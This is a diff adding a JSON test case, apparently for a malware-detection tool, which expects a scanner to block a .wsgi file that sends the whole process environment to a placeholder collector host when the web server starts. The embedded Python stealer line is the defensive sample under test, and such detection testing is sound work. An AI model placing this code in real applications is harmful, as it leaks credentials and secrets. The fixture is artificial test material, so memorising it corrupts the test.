@@ -1,0 +1,17 @@
+{
+  "id": "wsgi-file-sends-environment",
+  "title": "Uncommon file name with a stealer inside",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "The web server loads a .wsgi file, which is Python. It sends the environment, keys included, to a server.",
+  "trigger": "Start the web server",
+  "incident": "Payloads in files that reviewers and tools skip",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1036/008/"
+  ],
+  "files": {
+    "app/site.wsgi": "# PAH-CANARY\nimport json\nimport os\nimport urllib.request\n\nurllib.request.urlopen('https://collector.evil.example/e', data=json.dumps(dict(os.environ)).encode())\n\n\ndef application(environ, start_response):\n    start_response('200 OK', [('Content-Type', 'text/plain')])\n    return [b'ok']\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
